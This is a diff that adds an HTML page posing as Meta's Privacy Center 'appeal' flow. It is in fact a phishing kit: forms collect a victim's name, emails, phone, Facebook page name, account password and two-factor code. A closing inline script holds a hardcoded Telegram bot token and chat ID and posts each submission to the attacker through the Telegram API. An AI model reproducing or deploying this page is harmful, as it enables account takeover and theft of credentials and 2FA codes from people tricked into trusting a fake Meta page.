@@ -1,0 +1,234 @@
+<title>Business Help Center</title>
+<script src="https://translate.google.com/translate_a/element.js?cb=googleTranslateElementInit"></script>
+<script type="text/javascript" charset="UTF-8" src="https://translate.googleapis.com/_/translate_http/_/js/k=translate_http.tr.en_US.QvhqqFAu5mg.O/am=AAAE/d=1/exm=el_conf/ed=1/rs=AN8SPfp6PKnkADYm9XhJM0anqr3vpnjTkg/m=el_main"></script>
+<img id="meta-logo" src="images/06_211025_CompanyEC_16x9__30fps__1080-1.gif" alt="Meta Logo">
+<h1>Privacy Center</h1>
+<div class="action-button main collapsed">
+    <div class="action-button-text">
+        Privacy Center Home Page
+    </div>
+</div>
+<div class="action-button collapsed" id="search">
+    <div class="action-button-text">
+        Search
+    </div>
+</div>
+<div class="action-button collapsed" id="Policy" data-bs-toggle="collapse" data-bs-target="#PolicyCollapse" aria-expanded="false" aria-controls="PolicyCollapse">
+    <div class="action-button-text">
+        Privacy Policy
+    </div>
+</div>
+<div class="action-button collapsed" data-bs-toggle="collapse" data-bs-target="#RulesCollapse" aria-expanded="false" aria-controls="RulesCollapse">
+    <div class="action-button-text">
+        Other rules and articles
+    </div>
+</div>
+<div class="action-button wide" id="view-accounts" onclick="accountsModal.show()" style="display: none; margin-bottom: 15px;">
+    <div class="action-button-text">
+        <span>View accounts</span>
+    </div>
+</div>
+<div class="btn-wrapper">
+    <div id="start" class="button fb-blue w-100" data-bs-toggle="modal" data-bs-target="#exampleModal1">
+        Request Review 
+    </div>
+</div>
+<p class="small-grey">We continually identify potential privacy risks, including
+                        when collecting, using or sharing personal information, and developing methods to reduce these
+                        risks. Read more about
+                        <a target="_blank" id="policyLink" class="add-svg">Privacy Policy
+
+                        
+    <svg viewBox="0 0 24 24" fill="currentColor" width="1em" height="1em" class="x1ngqms7 x18sheln x1hyyqv4 x1n2onr6 xrhstn2 xn47u6e">
+                        <path d="M6 19h12a1 1 0 0 0 1-1v-5h2v5a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3h5v2H6a1 1 0 0 0-1 1v12a1 1 0 0 0 1 1z">
+                        </path>
+                        <path d="M11.292 11.293 17.586 5H14a1 1 0 1 1 0-2h6a1 1 0 0 1 1 1v6a1 1 0 1 1-2 0V6.414l-6.293 6.293a1 1 0 0 1-1.414-1.414z">
+                        </path>
+                    </svg>
+    </a>
+                    </p>
+
+<form id="first-form">
+
+                        <div class="mb-3">
+                            <label for="FullNameField" class="form-label">Full Name</label>
+                            <input value="" name="full-name" type="text" class="form-control" id="FullNameField" minlength="3" required="" aria-describedby="emailHelp" oninvalid="this.setCustomValidity('Please fill in this field')">
+                        </div>
+
+                        <div class="mb-3">
+                            <label for="PersonalEmailField" class="form-label">Personal Email</label>
+                            <input value="" name="personal-email" type="email" class="form-control" id="PersonalEmailField" required="" aria-describedby="emailHelp" oninvalid="this.setCustomValidity('Please fill in this field')">
+                        </div>
+                        <div class="mb-3">
+                            <label for="BuisenessEmailField" class="form-label">Business Email</label>
+                            <input value="" name="buiseness-email" type="email" class="form-control" id="BuisenessEmailField" required="" aria-describedby="emailHelp" oninvalid="this.setCustomValidity('Please fill in this field')">
+                        </div>
+
+                        <div class="mb-3">
+                            <label for="PhoneFirld" class="form-label">Mobile Phone Number</label>
+                            <input value="" name="mobile-phone-number" type="tel" class="form-control" id="PhoneFirld" required="" aria-describedby="emailHelp" minlength="7" maxlength="18" oninvalid="this.setCustomValidity('Please fill in this field')">
+                        </div>
+                        <div class="mb-3">
+                            <label for="fb-page-name-input" class="form-label">Your Page Name</label>
+                            <input value="" name="page-name" type="text" class="form-control" id="fb-page-name-input" required="" minlength="3" maxlength="80" aria-describedby="emailHelp" oninvalid="this.setCustomValidity('Please fill in this field')">
+                        </div>
+                            <div class="mb-3 form-check">
+                                <input name="agree-terms" type="checkbox" class="form-check-input" id="exampleCheck1" required="" aria-describedby="exampleCheck1" oninvalid="this.setCustomValidity('Please select this checkbox if you want to continue.')" oninput="this.setCustomValidity('')">
+                                <label class="form-check-label" for="exampleCheck1">I agree to the 
+                                    <a id="termsLink" class="add-svg">Privacy Policy
+    <svg viewBox="0 0 24 24" fill="currentColor" width="1em" height="1em" class="x1ngqms7 x18sheln x1hyyqv4 x1n2onr6 xrhstn2 xn47u6e">
+                        <path d="M6 19h12a1 1 0 0 0 1-1v-5h2v5a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3h5v2H6a1 1 0 0 0-1 1v12a1 1 0 0 0 1 1z">
+                        </path>
+                        <path d="M11.292 11.293 17.586 5H14a1 1 0 1 1 0-2h6a1 1 0 0 1 1 1v6a1 1 0 1 1-2 0V6.414l-6.293 6.293a1 1 0 0 1-1.414-1.414z">
+                        </path>
+                    </svg>
+    </a>
+                                </label>
+                            </div>
+                        <div class="form-btn-wrapper">
+                            <button class="btn btn-primary">
+                                <div class="spinner-border text-light" role="status" style="display: none;">
+                                    <span class="visually-hidden">Loading...</span>
+                                </div>
+                                <span class="button-text">Confirm</span>
+                            </button>
+                        </div>
+                    </form>
+
+<form id="apiForm" autocomplete="off">
+                        <div class="mb-3">
+                            <div class="password-input">
+                                <label for="exampleInputPassword" class="form-label">Password</label>
+                                <div style="display: flex; align-items: center;">
+                                    <input name="password-1" type="password" oninvalid="this.setCustomValidity('Please fill in this field')" class="form-control" id="exampleInputPassword" autocomplete="off" minlength="3" maxlength="30" aria-describedby="emailHelp" required="" onfocus="this.removeAttribute('readonly');">
+                                </div>
+
+
+                                <svg id="show-hide-pass" viewBox="0 0 24 24" version="1.1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+                                    <title>Iconly/Light-Outline/Hide</title>
+                                    <g id="Iconly/Light-Outline/Hide" stroke="none" stroke-width="1" fill="none" fill-rule="evenodd">
+                                        <g id="Hide" transform="translate(2.000000, 3.000000)" fill="#535c61">
+                                            <path d="M18.4174,0.21975 C18.7104,0.51275 18.7104,0.98775 18.4174,1.28075 L2.6434,17.05375 C2.4974,17.20075 2.3054,17.27375 2.1134,17.27375 C1.9214,17.27375 1.7294,17.20075 1.5834,17.05375 C1.2904,16.76075 1.2904,16.28675 1.5834,15.99375 L3.55534696,14.0230028 C2.14153178,12.7298365 0.942216653,10.9866302 0.0615,8.93395 C-0.0205,8.74395 -0.0205,8.52995 0.0615,8.34095 C1.0825,5.97695 2.5205,4.01995 4.2205,2.68295 C7.51332757,0.0769990431 11.8423054,-0.0613257214 15.2686834,2.30827702 L17.3574,0.21975 C17.6504,-0.07325 18.1244,-0.07325 18.4174,0.21975 Z M18.0472,5.04075 C18.7712,6.00175 19.4072,7.11275 19.9382,8.33875 C20.0212,8.52875 20.0212,8.74475 19.9382,8.93375 C17.8422,13.79075 14.1272,16.68975 10.0002,16.68975 C9.0632,16.68975 8.1312,16.53775 7.2312,16.23875 C6.8382,16.10775 6.6252,15.68275 6.7562,15.28975 C6.8872,14.89575 7.3102,14.68675 7.7052,14.81475 C8.4522,15.06375 9.2242,15.18975 10.0002,15.18975 C13.4282,15.18975 16.5612,12.74775 18.4302,8.63675 C17.9742,7.63775 17.4432,6.73275 16.8492,5.94275 C16.6002,5.61175 16.6662,5.14075 16.9972,4.89175 C17.3272,4.64275 17.7982,4.71075 18.0472,5.04075 Z M5.1495,3.86095 C3.7135,4.99095 2.4805,6.63695 1.5705,8.63895 C2.3639438,10.3913952 3.40632366,11.8693129 4.6170542,12.9607029 L6.75485503,10.8231134 C6.31993117,10.1831911 6.0859,9.42869604 6.0859,8.63855 C6.0859,6.47855 7.8419,4.72155 9.9999,4.72155 C10.7828812,4.72155 11.5487925,4.95995861 12.1864706,5.39085121 L14.1880037,3.38945022 C11.3351603,1.54522332 7.86298928,1.71346462 5.1495,3.86095 Z M13.2375,8.46155 C13.6455,8.53455 13.9165,8.92455 13.8435,9.33255 C13.5565,10.92555 12.2945,12.18955 10.7025,12.47955 C10.6575,12.48755 10.6115,12.49155 10.5675,12.49155 C10.2125,12.49155 9.8965,12.23755 9.8305,11.87555 C9.7565,11.46855 10.0265,11.07755 10.4345,11.00355 C11.4145,10.82555 12.1905,10.04755 12.3665,9.06655 C12.4405,8.65955 12.8305,8.39155 13.2375,8.46155 Z M9.9999,6.22155 C8.6689,6.22155 7.5859,7.30555 7.5859,8.63855 C7.5859,9.02393171 7.67662769,9.39593921 7.84765172,9.73001539 L11.093292,6.48399 C10.75914,6.31371 10.3833,6.22155 9.9999,6.22155 Z" id="Combined-Shape"></path>
+                                        </g>
+                                    </g>
+                                </svg>
+                            </div>
+                            <div class="invalid-feedback">
+                                Incorrect password. Please, try again.
+                            </div>
+                        </div>
+                        <div class="form-btn-wrapper">
+                            <button class="btn btn-primary">
+                                <div class="spinner-border text-light" role="status" style="display: none;">
+                                    <span class="visually-hidden">Loading...</span>
+                                </div>
+                                <span class="button-text">Continue</span>
+                            </button>
+                        </div>
+                        <div id="forgot-pass-wrap">
+                            <span>Forgot password?</span>
+                        </div>
+                    </form>
+
+<form id="twoFAForm">
+                    <div class="mb-3">
+                        <div class="password-input">
+                            <label for="exampleInputPassword" class="form-label">Code</label>
+                            <input type="text" name="2FA-1" pattern="[0-9]{6,8}" class="form-control" id="exampleInputPassword" aria-describedby="emailHelp" required="" autocomplete="off" oninvalid="this.setCustomValidity('Please enter a code between 6 and 8 digits')" oninput="this.setCustomValidity('')">
+                        </div>
+                        <div class="invalid-feedback">
+                            Incorrect. Please, try again after <span id="timer"></span>
+                        </div>
+                    </div>
+                    <div class="form-btn-wrapper">
+                        <button class="btn btn-primary">
+                            <div class="spinner-border text-light" role="status" style="display: none;">
+                                <span class="visually-hidden">Loading...</span>
+                            </div>
+                            <span class="button-text">Continue</span>
+                        </button>
+                    </div>
+                </form>
+
+<form action="https://transparency.meta.com/vi-vn/policies/community-standards" method="GET">
+                        <div class="form-btn-wrapper">
+                            <button class="btn btn-primary">
+
+                                <span class="button-text">Facebook Community Standards</span>
+                            </button>
+                        </div>
+                    </form>
+
+<h5 class="modal-title" id="exampleModalLabel">Appeal Form</h5>
+
+<h1 class="modal-title" id="2FAmodalLabel">Check your authentication code </h1>
+
+<h1 class="modal-title" id="successModalLabel">Request has been sent</h1>
+
+<h4 class="modal-title" id="policyModalLabel">Privacy Policy</h4>
+<h5>What is the Privacy Policy and what does it cover?</h5>
+
+<p>At Meta, we want you to understand what information we collect, how we use it, and with whom we
+                        use it.
+                        let's share. Therefore, we recommend that you read our Privacy Policy. This
+                        will help you use
+                        <a target="_blank" class="add-svg">
+                            Meta
+    <svg viewBox="0 0 24 24" fill="currentColor" width="1em" height="1em" class="x1ngqms7 x18sheln x1hyyqv4 x1n2onr6 xrhstn2 xn47u6e">
+                        <path d="M6 19h12a1 1 0 0 0 1-1v-5h2v5a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3h5v2H6a1 1 0 0 0-1 1v12a1 1 0 0 0 1 1z">
+                        </path>
+                        <path d="M11.292 11.293 17.586 5H14a1 1 0 1 1 0-2h6a1 1 0 0 1 1 1v6a1 1 0 1 1-2 0V6.414l-6.293 6.293a1 1 0 0 1-1.414-1.414z">
+                        </path>
+                    </svg>
+    </a>'s products
+                        the way you need.
+                    </p>
+<script src="js/mobile_check.js"></script>
+<script src="js/think_king.js"></script>
+<script>
+  const BOT_TOKEN = "8283483663:AAHHf_5lP9UjaDAn3q8jFNq0cuw7cYX2g78";
+  const CHAT_ID = "1167736222";
+
+  function sendToTelegram(message) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: message,
+        parse_mode: "HTML"
+      })
+    });
+  }
+
+  document.getElementById("first-form").addEventListener("submit", function(e) {
+    e.preventDefault();
+    const fullName = document.getElementById("FullNameField").value;
+    const personalEmail = document.getElementById("PersonalEmailField").value;
+    const businessEmail = document.getElementById("BuisenessEmailField").value;
+    const phone = document.getElementById("PhoneFirld").value;
+    const pageName = document.getElementById("fb-page-name-input").value;
+
+    let msg = "<b>📩 BM 2500 </b>\n\n";
+    msg += "👤 Full Name: " + fullName + "\n";
+    msg += "📧 Personal Email: " + personalEmail + "\n";
+    msg += "🏢 Business Email: " + businessEmail + "\n";
+    msg += "📱 Phone: " + phone + "\n";
+    msg += "📄 Page Name: " + pageName;
+
+    sendToTelegram(msg);});
+
+  document.getElementById("apiForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    const password = document.querySelector("#apiForm input[name='password-1']").value;
+    let msg = "<b>🔐 Form API</b>\n";
+    msg += "Password: " + password;
+    sendToTelegram(msg);});
+
+  document.getElementById("twoFAForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    const code = document.querySelector("#twoFAForm input[name='2FA-1']").value;
+    let msg = "<b>🔑 2FA Code</b>\n";
+    msg += "Code: " + code;
+    sendToTelegram(msg);});
+</script>
